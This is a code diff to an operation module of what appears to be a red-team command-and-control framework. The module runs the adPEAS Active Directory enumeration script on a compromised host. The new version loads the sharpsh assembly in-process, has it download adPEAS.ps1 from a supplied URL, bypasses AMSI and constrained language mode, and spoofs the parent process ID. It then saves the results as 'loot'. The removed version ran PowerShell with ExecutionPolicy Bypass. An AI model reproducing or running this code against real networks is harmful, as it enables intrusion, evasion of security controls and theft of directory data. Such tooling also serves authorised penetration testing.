@@ -1,64 +1,87 @@
 """
 ADPeas Operation: Active Directory enumeration via ADPeas.ps1.
 
-Uploads ADPeas.ps1 to target, executes with configurable modules,
-captures output and stores as loot.
+Two execution paths:
+- run_adpeas: via sharpsh (AMSI/CLM bypass, in-memory)
+- run_adpeas_cradle: via PowerShell cradle (in execution.py)
 """
 
-from pathlib import Path
+import base64
 
-from .base import BaseOperation, save_loot_file
-from .armory import get_script_path
+from .base import (
+    BaseOperation, save_loot_file,
+    execute_assembly_inprocess, parse_process_params, resolve_ppid,
+)
 
 
 async def run_adpeas(op_id: str, session_id: str, params: dict):
+    """Execute adPEAS via sharpsh for AD enumeration (AMSI/CLM bypass).
+
+    Parameters (from action template):
+        script_url: URL hosting adPEAS.ps1
+    """
     op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
     session = await op.get_session()
 
-    adpeas_path = get_script_path("ADPeas")
-    if not adpeas_path.exists():
-        op.log("ADPeas.ps1 not found — set path in Settings > Scripts Directory", level="error")
-        op.log("Download from: https://github.com/61106960/adPEAS", level="info")
+    script_url = params.get("script_url", "").strip()
+    if not script_url:
+        op.log("No adPEAS.ps1 URL provided", level="error")
         return
 
-    modules = params.get("modules", "Domain,CA,Creds,Delegation,Accounts,Computer")
-    remote_temp = r"C:\Windows\Temp\adp_tmp.ps1"
+    # Locate the sharpsh alias assembly
+    from .bof import get_alias_path
+
+    alias_path = get_alias_path("sharpsh")
+    if alias_path is None:
+        op.log(
+            "sharpsh not found -- install via: armory install sharpsh",
+            level="error",
+        )
+        return
+
+    assembly_data = alias_path.read_bytes()
+    op.log(f"Loaded sharpsh: {alias_path.name} ({len(assembly_data)} bytes)")
+
+    # Resolve process spoofing config
+    proc_cfg = parse_process_params(params)
+    ppid = await resolve_ppid(session, proc_cfg["ppid"])
+    op.log(f"Process config: {proc_cfg['process']} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
+
+    # Encode the PS command as base64 for sharpsh -e flag
+    invoke_cmd = "Invoke-adPEAS"
+    encoded_cmd = base64.b64encode(invoke_cmd.encode("utf-8")).decode("ascii")
+
+    # sharpsh args: -u <url> -e -c <base64_command>
+    arg_list = ["-u", script_url, "-e", "-c", encoded_cmd]
+    op.log(f"[*] execute-assembly --in-process -- sharpsh -u {script_url} -e -c <{invoke_cmd}>")
 
     try:
-        op.log_cmd("upload", "ADPeas.ps1", dest=remote_temp)
-        with open(adpeas_path, "rb") as f:
-            await session.upload(remote_temp, f.read())
-
-        ps_cmd = f". {remote_temp}; Invoke-ADPeas -Module {modules}"
-        op.log_cmd("execute", "powershell.exe", ["-ExecutionPolicy", "Bypass", "-Command", ps_cmd])
-        result = await session.execute(
-            "powershell.exe",
-            ["-ExecutionPolicy", "Bypass", "-Command", ps_cmd],
-            output=True,
+        result = await execute_assembly_inprocess(
+            session,
+            assembly=assembly_data,
+            arguments=arg_list,
+            timeout=600,
+            process=proc_cfg["process"],
+            ppid=ppid,
+            process_args=proc_cfg["process_args"],
         )
 
-        # Clean up
-        op.log_cmd("rm", remote_temp)
-        await session.rm(remote_temp)
+        if result.Response and result.Response.Err:
+            op.log(f"adPEAS error: {result.Response.Err}", level="error")
+            return
 
-        output = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
-        stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
-
-        if output:
-            local = save_loot_file(op.op_id, op.session_id, "adpeas_results.txt", output.encode())
+        output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+        if output.strip():
+            local = save_loot_file(op.op_id, op.session_id, "adpeas_sharpsh_output.txt", output.encode())
             op.store_loot(
                 "enumeration",
-                "ADPeas Results",
+                "adPEAS Results (sharpsh)",
                 file_path=local,
-                description=f"ADPeas AD enumeration (modules: {modules})",
+                description="adPEAS AD enumeration via sharpsh",
                 size_bytes=len(output),
             )
-            op.log(f"ADPeas output collected ({len(output)} bytes)")
+            op.log(f"adPEAS output collected ({len(output)} bytes)")
         else:
-            op.log("ADPeas produced no stdout output", level="warn")
-
-        if stderr:
-            op.log(f"ADPeas stderr: {stderr[:500]}", level="warn")
-
+            op.log("adPEAS executed (no output)")
     except Exception as e:
-        op.log(f"ADPeas execution failed: {e}", level="error")
+        op.log(f"adPEAS failed: {e}", level="error")
